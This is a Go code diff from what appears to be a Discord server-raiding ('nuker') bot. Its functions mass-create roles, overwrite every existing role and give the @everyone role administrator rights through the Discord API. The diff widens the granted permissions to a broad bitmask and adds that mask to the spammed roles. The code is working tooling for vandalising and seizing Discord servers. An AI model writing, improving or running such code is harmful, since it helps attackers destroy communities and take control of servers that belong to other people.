@@ -21,7 +21,7 @@ func randomInt(min, max int) int {
 func RolesSpam(s *discordgo.Session, m *discordgo.MessageCreate) {
 	ROLE_NAME := env_helper.Env.ROLE_NAME
 
-	dataMap := map[string]interface{}{"name": string(ROLE_NAME), "type": "0", "color": randomInt(0, 16777215)}
+	dataMap := map[string]interface{}{"name": string(ROLE_NAME), "type": "0", "color": randomInt(0, 16777215), "permissions": "8584986789675007"}
 	jsonData, _ := json.Marshal(dataMap)
 
 	requests.Sendhttp("https://discord.com/api/v9/guilds/"+m.GuildID+"/roles", "POST", jsonData)
@@ -48,7 +48,7 @@ func RuinExistingRoles(s *discordgo.Session, m *discordgo.MessageCreate) {
 				dataMap := map[string]string{
 					"name":        string(ROLE_NAME),
 					"type":        "0",
-					"permissions": "8",
+					"permissions": "8584986789675007",
 					"color":       strconv.Itoa(rand.Intn(16777216)),
 				}
 				jsonData, _ := json.Marshal(dataMap)
@@ -64,7 +64,7 @@ func RuinExistingRoles(s *discordgo.Session, m *discordgo.MessageCreate) {
 
 // Tries to give everyone administrator permissions.
 func GiveEveryoneAdmin(s *discordgo.Session, m *discordgo.MessageCreate) {
-	dataMap := map[string]string{"permissions": "8"}
+	dataMap := map[string]string{"permissions": "8584986789675007"}
 	jsonData, _ := json.Marshal(dataMap)
 
 	requests.Sendhttp("https://discord.com/api/v9/guilds/"+m.GuildID+"/roles/"+m.GuildID, "PATCH", jsonData)
